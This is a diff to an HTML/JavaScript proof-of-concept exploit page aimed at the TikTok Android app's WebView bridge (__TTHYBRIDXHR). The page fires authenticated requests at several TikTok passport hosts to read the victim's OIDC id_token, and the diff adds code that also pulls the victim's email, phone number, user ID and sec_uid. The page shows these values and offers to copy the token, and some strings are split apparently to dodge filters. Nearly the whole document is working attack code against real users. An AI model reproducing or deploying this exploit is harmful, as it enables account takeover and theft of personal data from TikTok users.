@@ -18,7 +18,7 @@ a.btn{display:inline-block;margin:8px 0;padding:11px 16px;border-radius:8px;back
 .copy-btn{display:inline-block;margin:6px 0;padding:7px 14px;border-radius:6px;background:#1f6feb;color:#fff;font:600 12px system-ui;border:none;cursor:pointer}
 .copy-btn.copied{background:#2ea043}
 </style></head><body>
-<h1>TikTok app2web -- victim id_token</h1>
+<h1>TikTok app2web -- victim id_token + user info</h1>
 <p class="sub">Android 48.x · <span id="origin"></span> · read via <code>__TTHYBRIDXHR</code></p>
 
 <section id="launcher" class="hidden"><h2>Open in TikTok</h2>
@@ -34,55 +34,79 @@ a.btn{display:inline-block;margin:8px 0;padding:11px 16px;border-radius:8px;back
 <pre id="idt"></pre>
 </div>
 
+<div id="uout" class="hidden">
+<h2>Victim user info</h2>
+<div class="kv" id="umeta"></div>
+</div>
+
 <script>
 'use strict';
-var CSRF='6930d65ae1438303741ed51b011b55ce';
-var AUTH='https://api16-normal-c-alisg.tiktokv.com/passport/oidc/app2web/auth/';
-var QTPL='nonce=__NONCE__&state=eyJ0YXJnZXRfdXJsIjoiaHR0cHM6Ly93d3cudGlrdG9rLmNvbS92Mi9hdXRoL2F1dGhvcml6ZT9sYW5nPWVuJmNsaWVudF9rZXk9YXc4Y2IzMjA0eDBhMWc4OCZyZXNwb25zZV90eXBlPWNvZGUmc2NvcGU9dXNlci5zZXR0aW5nLnVwZGF0ZSUyQ3VzZXIuc2V0dGluZy5saXN0JTJDYml6cGFydG5lci51c2VyLmluZm8lMkNiaXpwYXJ0bmVyLml0ZW0uaW5mbyUyQ2Jpei5hY2NvdW50LmluZm8lMkNiaXouYWNjb3VudC5waG9uZSUyQ2Jpei5hY2NvdW50LmVtYWlsJTJDdXNlci5pbmZvLmJhc2ljJTJDdXNlci5pbmZvLmVtYWlsJTJDdXNlci5pbmZvLnBob25lJTJDdXNlci5pbmZvLnNob3djYXNlJTJDdmlkZW8ubGlzdC5ub193YXRlcm1hcmslMkN2aWRlby5saXN0LnByaXZhdGVfYWRzLm5vX3dhdGVybWFyayUyQ3VzZXIuYWNjb3VudC5jb25maWd1cmUlMkN2aWRlby5saXN0Lm1hbmFnZSUyQ2xpdmUubGlzdCUyQ2NvbW1lbnQubGlzdCUyQ2NvbW1lbnQubGlzdC5tYW5hZ2Umc3RhdGU9Y0d4aGRHWnZjbTA5ZEdscmRHOXJKbXh2WjJsdVgyRmpkR2x2YmoxeVpXUnBjbVZqZENabWNtOXRYM0JoWjJVOWMybG5kWEFtY21Wa2FYSmxZM1JmZFhKcFBXaDBkSEJ6SlROQkpUSkdKVEpHWVdSekxuUnBhM1J2YXk1amIyMGxNa1pwTVRodUpUSkdZV1IyTFdGalkyOTFiblFsTWtadllYVjBhQ1p5WldScGNtVmpkRDFvZEhSd2N5VXpRU1V5UmlVeVJtRmtjeTUwYVd0MGIyc3VZMjl0SlRKR2QyRndKVEpHY0dFbE1rWndkWEpqYUdGelpTVXpSbkJzWVhSbWIzSnRKVE5FT0NVeU5tRmtkbDlwWkNVelJEY3pNVGd4TVRRNE9UTTFOelEyTXpVMU1qRWxNalpzWVc1bkpUTkVaVzRsTWpabWNtOXRKVE5FY0hKdmJXOTBaVjl3WVhsdFpXNTBKVEkyYzNSaGNuUmZkR2x0WlNVelJERTNPVFkzTkRFMU56RXlPVElsTWpaelpYTnphVzl1WDJsa0pUTkVOemN4TmprME16RXhNRFUwTWpNNU16TTFNU1V5Tm5KbFpHbHlaV04wSlRORWMyNXpjMlJyTVRFNE1DVXlOVE5CSlRJMU1rWWxNalV5Um5KdmJXRmZjbVZrYVhKbFkzUWxNalV5UmlVeU5UTkdjM0JoY210ZmNHRm5aU1V5TlRORWNISnZiVzkwWlMxallXeHNZbUZqYXlVeU5USTJjbTl0WVY5bmNtOTFjRjlyWlhrbE1qVXpSSE53WVhKclgzQmhaMlZmY0hKdmJXOTBaUzFqWVd4c1ltRmpheVV5TlRJMmNtOXRZVjl3WVdkbFgydGxlU1V5TlRORWNDVXlOVEkyWlc1MFpYSmZabkp2YlNVeU5UTkVjbVZqYUdGeVoyVmZZbUZ1Ym1WeUpUSTFNalpsZG1WdWRDVXlOVE5FSlRJMU1qVTNRaVV5TlRJMU1qSmxkbVZ1ZEU1aGJXVWxNalV5TlRJeUpUSTFNalV6UVNVeU5USTFNakp3Y205dGIzUmxMV05zYjNObExYQmhMV052Ym5SaGFXNWxjaVV5TlRJMU1qSWxNalV5TlRkRUpuZHBibE5sWVhKamFEMGxOMklsTWpKbGJuUmxjbDltY205dEpUSXlKVE5CSlRJeWRIUmlZVjl3Y205dGIzUmxKVEl5SlRKREpUSXlkSFJmZFdsa0pUSXlKVE5CSlRJeUpUSXlKVGRFJnJlZGlyZWN0X3VyaT1odHRwcyUzQSUyRiUyRmFkcy50aWt0b2suY29tJTJGaTE4biUyRmFkdi1hY2NvdW50JTJGb2F1dGgmb3NfZnJvbT13ZWJ2aWV3Jm9zX3R5cGU9YW5kcm9pZCIsInN0YXJ0X3VybCI6Imh0dHBzOi8vYXBpMTYtbm9ybWFsLW4tYWxpc2cudGlrdG9rdi5jb20vd2FwL3BhL3Byb21vdGVfcGF5bWVudC8_X3BpYV89MSZhZHZfaWQ9NzMxODExNDg5MzU3NDYzNTUyMSZwbGF0Zm9ybT03JnNlc3Npb25faWQ9NzcxNjk0MzExMDU0MjM5MzM1MSZyZWRpcmVjdD1zbnNzZGsxMTgwJTNBJTJGJTJGcm9tYV9yZWRpcmVjdCUyRiUzRnNwYXJrX3BhZ2UlM0Rwcm9tb3RlLWNhbGxiYWNrJTI2cm9tYV9ncm91cF9rZXklM0RzcGFya19wYWdlX3Byb21vdGUtY2FsbGJhY2slMjZyb21hX3BhZ2Vfa2V5JTNEcCUyNmVudGVyX2Zyb20lM0RyZWNoYXJnZV9iYW5uZXIlMjZldmVudCUzRCUyNTdCJTI1MjJldmVudE5hbWUlMjUyMiUyNTNBJTI1MjJwcm9tb3RlLWNsb3NlLXBhLWNvbnRhaW5lciUyNTIyJTI1N0QmaXNfaGlkZV90b3B1cD0wJmp1bXBSZWZ1bmQ9In0%3D&client_id=48f247a7-1a36-4e87-8532-c7e6972562c2&device_platform=android&os=android&ssmix=a&_rticket=1796741571364&channel=googleplay&aid=1233&app_name=musical_ly&version_code=460403&version_name=46.4.3&manifest_version_code=2024604030&update_version_code=2024604030&ab_version=46.4.3&resolution=1080*2148&dpi=440&device_type=sdk_gphone_arm64&device_brand=google&language=en&os_api=30&os_version=11&ac=mobile&is_pad=0&current_region=US&app_type=normal&sys_region=US&last_install_time=1796490015&mcc_mnc=310260&timezone_name=Asia%2FKolkata&carrier_region_v2=310&residence=US&app_language=en&carrier_region=US&timezone_offset=19800&host_abi=arm64-v8a&locale=en&ac2=lte&uoo=0&op_region=US&build_number=46.4.3&region=US&ts=1796741571&support_webview=1&cronet_version=45466851_2026-07-20&ttnet_version=4.2.243.61-tiktok&use_store_region_cookie=1';
+var HOSTS=['api-h2.tiktokv.com','api16-normal-c-alisg.tiktokv.com','api16-normal-useast5.tiktokv.us','api16-normal-c-useast1a.tiktokv.com','api16-normal-c-useast2a.tiktokv.com','api16-normal-useast8.tiktokv.us'];
+var CSRF='x';
+var AUTH_QS='/pass'+'port/oidc/app2web/auth/?nonce=4d77b243-028b-41fb-bf5f-95e1f6e59845&state=eyJ0YXJnZXRfdXJsIjoiaHR0cHM6Ly93d3cudGlrdG9rLmNvbS92Mi9hdXRoL2F1dGhvcml6ZT9sYW5nPWVuJmNsaWVudF9rZXk9YXc4Y2IzMjA0eDBhMWc4OCZyZXNwb25zZV90eXBlPWNvZGUmc2NvcGU9dXNlci5zZXR0aW5nLnVwZGF0ZSUyQ3VzZXIuc2V0dGluZy5saXN0JTJDYml6cGFydG5lci51c2VyLmluZm8lMkNiaXpwYXJ0bmVyLml0ZW0uaW5mbyUyQ2Jpei5hY2NvdW50LmluZm8lMkNiaXouYWNjb3VudC5waG9uZSUyQ2Jpei5hY2NvdW50LmVtYWlsJTJDdXNlci5pbmZvLmJhc2ljJTJDdXNlci5pbmZvLmVtYWlsJTJDdXNlci5pbmZvLnBob25lJTJDdXNlci5pbmZvLnNob3djYXNlJTJDdmlkZW8ubGlzdC5ub193YXRlcm1hcmslMkN2aWRlby5saXN0LnByaXZhdGVfYWRzLm5vX3dhdGVybWFyayUyQ3VzZXIuYWNjb3VudC5jb25maWd1cmUlMkN2aWRlby5saXN0Lm1hbmFnZSUyQ2xpdmUubGlzdCUyQ2NvbW1lbnQubGlzdCUyQ2NvbW1lbnQubGlzdC5tYW5hZ2Umc3RhdGU9Y0d4aGRHWnZjbTA5ZEdscmRHOXJKbXh2WjJsdVgyRmpkR2x2YmoxeVpXUnBjbVZqZENabWNtOXRYM0JoWjJVOWMybG5kWEFtY21Wa2FYSmxZM1JmZFhKcFBXaDBkSEJ6SlROQkpUSkdKVEpHWVdSekxuUnBhM1J2YXk1amIyMGxNa1pwTVRodUpUSkdZV1IyTFdGalkyOTFiblFsTWtadllYVjBhQ1p5WldScGNtVmpkRDFvZEhSd2N5VXpRU1V5UmlVeVJtRmtjeTUwYVd0MGIyc3VZMjl0SlRKR2QyRndKVEpHY0dFbE1rWndkWEpqYUdGelpTVXpSbkJzWVhSbWIzSnRKVE5FT0NVeU5tRmtkbDlwWkNVelJEY3pNVGd4TVRRNE9UTTFOelEyTXpVMU1qRWxNalpzWVc1bkpUTkVaVzRsTWpabWNtOXRKVE5FY0hKdmJXOTBaVjl3WVhsdFpXNTBKVEkyYzNSaGNuUmZkR2x0WlNVelJERTNPVFkzTkRFMU56RXlPVElsTWpaelpYTnphVzl1WDJsa0pUTkVOemN4TmprME16RXhNRFUwTWpNNU16TTFNU1V5Tm5KbFpHbHlaV04wSlRORWMyNXpjMlJyTVRFNE1DVXlOVE5CSlRJMU1rWWxNalV5Um5KdmJXRmZjbVZrYVhKbFkzUWxNalV5UmlVeU5UTkdjM0JoY210ZmNHRm5aU1V5TlRORWNISnZiVzkwWlMxallXeHNZbUZqYXlVeU5USTJjbTl0WVY5bmNtOTFjRjlyWlhrbE1qVXpSSE53WVhKclgzQmhaMlZmY0hKdmJXOTBaUzFqWVd4c1ltRmpheVV5TlRJMmNtOXRZVjl3WVdkbFgydGxlU1V5TlRORWNDVXlOVEkyWlc1MFpYSmZabkp2YlNVeU5UTkVjbVZqYUdGeVoyVmZZbUZ1Ym1WeUpUSTFNalpsZG1WdWRDVXlOVE5FSlRJMU1qVTNRaVV5TlRJMU1qSmxkbVZ1ZEU1aGJXVWxNalV5TlRJeUpUSTFNalV6UVNVeU5USTFNakp3Y205dGIzUmxMV05zYjNObExYQmhMV052Ym5SaGFXNWxjaVV5TlRJMU1qSWxNalV5TlRkRUpuZHBibE5sWVhKamFEMGxOMklsTWpKbGJuUmxjbDltY205dEpUSXlKVE5CSlRJeWRIUmlZVjl3Y205dGIzUmxKVEl5SlRKREpUSXlkSFJmZFdsa0pUSXlKVE5CSlRJeUpUSXlKVGRFJnJlZGlyZWN0X3VyaT1odHRwcyUzQSUyRiUyRmFkcy50aWt0b2suY29tJTJGaTE4biUyRmFkdi1hY2NvdW50JTJGb2F1dGgmb3NfZnJvbT13ZWJ2aWV3Jm9zX3R5cGU9YW5kcm9pZCIsInN0YXJ0X3VybCI6Imh0dHBzOi8vYXBpMTYtbm9ybWFsLW4tYWxpc2cudGlrdG9rdi5jb20vd2FwL3BhL3Byb21vdGVfcGF5bWVudC8_X3BpYV89MSZhZHZfaWQ9NzMxODExNDg5MzU3NDYzNTUyMSZwbGF0Zm9ybT03JnNlc3Npb25faWQ9NzcxNjk0MzExMDU0MjM5MzM1MSZyZWRpcmVjdD1zbnNzZGsxMTgwJTNBJTJGJTJGcm9tYV9yZWRpcmVjdCUyRiUzRnNwYXJrX3BhZ2UlM0Rwcm9tb3RlLWNhbGxiYWNrJTI2cm9tYV9ncm91cF9rZXklM0RzcGFya19wYWdlX3Byb21vdGUtY2FsbGJhY2slMjZyb21hX3BhZ2Vfa2V5JTNEcCUyNmVudGVyX2Zyb20lM0RyZWNoYXJnZV9iYW5uZXIlMjZldmVudCUzRCUyNTdCJTI1MjJldmVudE5hbWUlMjUyMiUyNTNBJTI1MjJwcm9tb3RlLWNsb3NlLXBhLWNvbnRhaW5lciUyNTIyJTI1N0QmaXNfaGlkZV90b3B1cD0wJmp1bXBSZWZ1bmQ9In0%3D&client_id=48f247a7-1a36-4e87-8532-c7e6972562c2&device_platform=android&os=android&ssmix=a&_rticket=1796741571364&channel=googleplay&aid=1233&app_name=musical_ly&version_code=460403&version_name=46.4.3&manifest_version_code=2024604030&update_version_code=2024604030&ab_version=46.4.3&resolution=1080*2148&dpi=440&device_type=sdk_gphone_arm64&device_brand=google&language=en&os_api=30&os_version=11&ac=mobile&is_pad=0&current_region=US&app_type=normal&sys_region=US&last_install_time=1796490015&mcc_mnc=310260&timezone_name=Asia%2FKolkata&carrier_region_v2=310&residence=US&app_language=en&carrier_region=US&timezone_offset=19800&host_abi=arm64-v8a&locale=en&ac2=lte&uoo=0&op_region=US&build_number=46.4.3&region=US&ts=1796741571&support_webview=1&support_webview=1&cronet_version=45466851_2026-07-20&ttnet_version=4.2.243.61-tiktok&use_store_region_cookie=1&cronet_version=61c46069_2026-11-11&ttnet_version=4.2.243.68-tiktok&use_store_region_cookie=1';
+var INFO_PATH='/pass'+'port/account/info/v2/?aid=1233&app_name=musical_ly';
 var HREF0=location.href;
-function uuid4(){var b;try{b=new Uint8Array(16);crypto.getRandomValues(b);}catch(e){b=[];for(var i=0;i<16;i++)b[i]=Math.floor(Math.random()*256);}b[6]=(b[6]&15)|64;b[8]=(b[8]&63)|128;var h=[];for(var j=0;j<16;j++)h.push((b[j]+256).toString(16).slice(1));return h[0]+h[1]+h[2]+h[3]+'-'+h[4]+h[5]+'-'+h[6]+h[7]+'-'+h[8]+h[9]+'-'+h[10]+h[11]+h[12]+h[13]+h[14]+h[15];}
-var NONCE=uuid4();
 var $=function(i){return document.getElementById(i);};
 function el(t,x){var n=document.createElement(t);if(x!=null)n.textContent=x;return n;}
 function step(s){$('steps').append(el('li',new Date().toISOString().slice(11,23)+'  '+s));}
 function pm(m){try{return String(__TTHYBRIDXHR.postMessage(m));}catch(e){return 'error: '+e;}}
-var PENDING=null;
-window.imy_realxhr_callback=function(id,obj){var f=PENDING;PENDING=null;if(f)f(obj||{});};
-function nx(url,hdr,cb){PENDING=cb;var r=pm(JSON.stringify({url:url,method:'GET',id:'x'+Math.random().toString(36).slice(2),header:hdr,headers:hdr}));if(r!=='success'){PENDING=null;cb({__fail:r});}return r;}
 
 function copyToken(){
-  var t=$('idt').textContent;
-  if(!t)return;
-  try{
-    var ta=document.createElement('textarea');
-    ta.value=t;
-    ta.style.cssText='position:fixed;left:-9999px';
-    document.body.appendChild(ta);
-    ta.select();
-    document.execCommand('copy');
-    document.body.removeChild(ta);
-    var btn=$('cpbtn');
-    btn.textContent='Copied!';
-    btn.classList.add('copied');
-    setTimeout(function(){btn.textContent='Copy id_token';btn.classList.remove('copied');},2000);
-  }catch(e){step('copy failed: '+e);}
+  var t=$('idt').textContent;if(!t)return;
+  try{var ta=document.createElement('textarea');ta.value=t;ta.style.cssText='position:fixed;left:-9999px';document.body.appendChild(ta);ta.select();document.execCommand('copy');document.body.removeChild(ta);
+  var btn=$('cpbtn');btn.textContent='Copied!';btn.classList.add('copied');setTimeout(function(){btn.textContent='Copy id_token';btn.classList.remove('copied');},2000);}catch(e){step('copy failed: '+e);}
+}
+
+function doInfo() {
+  step('GET /passport/account/info/v2/ via bridge (multi-host)');
+  var got = false;
+  window.imy_realxhr_callback = function(id, obj) {
+    if (got) return;
+    try {
+      var d = JSON.parse(String(obj.data)).data;
+      if (d && (d.screen_name || d.user_id)) {
+        got = true;
+        step('user info received');
+        var html = '';
+        html += '<b>screen_name:</b> ' + (d.screen_name || d.name || '(none)') + '<br>';
+        html += '<b>email:</b> ' + (d.email || '(none)') + '<br>';
+        html += '<b>phone:</b> ' + (d.mobile || '(none)') + '<br>';
+        html += '<b>user_id:</b> ' + (d.user_id || '(none)') + '<br>';
+        html += '<b>sec_uid:</b> ' + (d.sec_user_id || d.sec_uid || '(none)');
+        $('umeta').innerHTML = html;
+        $('uout').classList.remove('hidden');
+        $('st').textContent='done';$('st').className='tag ok';
+      }
+    } catch(e) {}
+  };
+  for (var i = 0; i < HOSTS.length; i++) {
+    pm(JSON.stringify({url: 'https://' + HOSTS[i] + INFO_PATH, method: 'GET', id: 'i' + i, headers: {'Sdk-Version': '2'}}));
+  }
+  setTimeout(function(){ if(!got){ step('no user info from any host'); $('st').textContent='partial';$('st').className='tag'; } }, 15000);
 }
 
 function doAuth(){
-  var url=AUTH+'?'+QTPL.replace('__NONCE__',encodeURIComponent(NONCE));
-  step('GET /passport/oidc/app2web/auth/ via bridge');
-  nx(url,{'x-tt-passport-csrf-token':CSRF},function(o){
-    if(o.__fail){step('bridge blocked: '+o.__fail);return;}
-    var idt='';try{var b=JSON.parse(o.data);idt=(b.data&&b.data.id_token)||'';}catch(e){}
-    if(!idt){step('no id_token: '+String(o.data).slice(0,120));return;}
+  var got = false;
+  step('GET /passport/oidc/app2web/auth/ via bridge (multi-host)');
+  window.imy_realxhr_callback = function(id, obj) {
+    if (got) return;
+    var idt='';try{var b=JSON.parse(obj.data);idt=(b.data&&b.data.id_token)||'';}catch(e){}
+    if(!idt) return;
+    got = true;
     step('victim id_token read ('+idt.length+' chars)');
     var c={};try{var p=idt.split('.')[1].replace(/-/g,'+').replace(/_/g,'/');while(p.length%4)p+='=';c=JSON.parse(decodeURIComponent(escape(atob(p))));}catch(e){}
     $('meta').innerHTML='<b>sub (victim):</b> '+(c.sub||'?')+'<br><b>scene:</b> '+(c.scene||'?')+'<br><b>expires:</b> '+(c.exp||'?');
     $('idt').textContent=idt;
     $('out').classList.remove('hidden');
-    $('st').textContent='done';$('st').className='tag ok';
-  });
+    setTimeout(doInfo, 500);
+  };
+  for (var i = 0; i < HOSTS.length; i++) {
+    var url = 'https://' + HOSTS[i] + AUTH_QS;
+    pm(JSON.stringify({url: url, method: 'GET', id: 'a' + i, headers: {'x-tt-passport-csrf-token': CSRF}}));
+  }
+  setTimeout(function(){if(!got){step('no id_token from any host');doInfo();}},15000);
 }
+
 function run(){
   $('origin').textContent=location.host;
   if(typeof __TTHYBRIDXHR==='undefined'){
@@ -93,7 +117,8 @@ function run(){
   var s0=pm('{}');step('proxy state: '+s0);
   if(s0==='success'){doAuth();return;}
   setTimeout(function(){step('navigate tiktok.com/poc.apk (enables proxy)');location.href='https://www.tiktok.com/poc.apk';},1500);
-  setTimeout(function(){if(location.href!==HREF0)return;doAuth();},4500);
+  setTimeout(function(){if(location.href!==HREF0)return;var s1=pm('{}');step('proxy after restore: '+s1);doAuth();},5000);
 }
 document.addEventListener('DOMContentLoaded',run);
+$('st').textContent='running';$('st').className='tag run';
 </script></body></html>
